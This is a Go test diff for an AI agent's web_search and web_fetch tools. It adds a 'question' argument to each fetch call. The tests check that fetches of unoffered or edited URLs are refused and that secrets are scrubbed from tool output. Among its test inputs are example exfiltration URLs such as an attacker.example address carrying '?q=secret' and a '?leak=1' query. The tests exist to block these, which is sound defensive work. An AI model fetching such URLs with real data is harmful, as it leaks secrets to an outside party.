@@ -44,7 +44,7 @@ func TestWebFetch_OnlyFetchesURLsFromSearchOrTheOperator(t *testing.T) {
 	w := &recordingWeb{results: []web.Result{{Title: "Release", URL: "https://github.com/ggml-org/llama.cpp/releases", Snippet: "notes"}}, text: "page"}
 	env := &ToolEnv{Web: w, OperatorURLs: urlsInText("please read https://docs.example.org/guide.")}
 
-	if _, err := runWebTool(t, env, "web_fetch", `{"url":"https://attacker.example/?q=secret"}`); err == nil || len(w.fetched) != 0 {
+	if _, err := runWebTool(t, env, "web_fetch", `{"url":"https://attacker.example/?q=secret","question":"what?"}`); err == nil || len(w.fetched) != 0 {
 		t.Fatalf("a URL nobody offered must be refused before any request: err=%v fetched=%v", err, w.fetched)
 	}
 	if _, err := runWebTool(t, env, "web_search", `{"query":"llama.cpp release"}`); err != nil {
@@ -52,17 +52,17 @@ func TestWebFetch_OnlyFetchesURLsFromSearchOrTheOperator(t *testing.T) {
 	}
 	// A search result may be fetched, in any equivalent spelling of the same URL...
 	for _, u := range []string{"https://github.com/ggml-org/llama.cpp/releases", "HTTPS://GitHub.com/ggml-org/llama.cpp/releases/", "https://github.com/ggml-org/llama.cpp/releases#top"} {
-		if _, err := runWebTool(t, env, "web_fetch", `{"url":"`+u+`"}`); err != nil {
+		if _, err := runWebTool(t, env, "web_fetch", `{"url":"`+u+`","question":"what?"}`); err != nil {
 			t.Errorf("fetch of a search result %q: %v", u, err)
 		}
 	}
 	// ...but not an edited one: appending a query string is how data would leave.
 	n := len(w.fetched)
-	if _, err := runWebTool(t, env, "web_fetch", `{"url":"https://github.com/ggml-org/llama.cpp/releases?leak=1"}`); err == nil || len(w.fetched) != n {
+	if _, err := runWebTool(t, env, "web_fetch", `{"url":"https://github.com/ggml-org/llama.cpp/releases?leak=1","question":"what?"}`); err == nil || len(w.fetched) != n {
 		t.Errorf("an edited search-result URL must be refused: err=%v", err)
 	}
 	// A URL the operator typed is fine, trailing punctuation from the sentence aside.
-	if _, err := runWebTool(t, env, "web_fetch", `{"url":"https://docs.example.org/guide"}`); err != nil {
+	if _, err := runWebTool(t, env, "web_fetch", `{"url":"https://docs.example.org/guide","question":"what?"}`); err != nil {
 		t.Errorf("an operator-written URL: %v", err)
 	}
 }
@@ -83,7 +83,7 @@ func TestWebTools_ScrubSecretsFromTheirOutput(t *testing.T) {
 	if strings.Contains(string(b), secret) || strings.Contains(string(b), "abcdefghijklmnopqrstuv") {
 		t.Errorf("search output carries a secret: %s", b)
 	}
-	res, err = runWebTool(t, env, "web_fetch", `{"url":"https://example.org/a"}`)
+	res, err = runWebTool(t, env, "web_fetch", `{"url":"https://example.org/a","question":"what?"}`)
 	if err != nil {
 		t.Fatal(err)
 	}
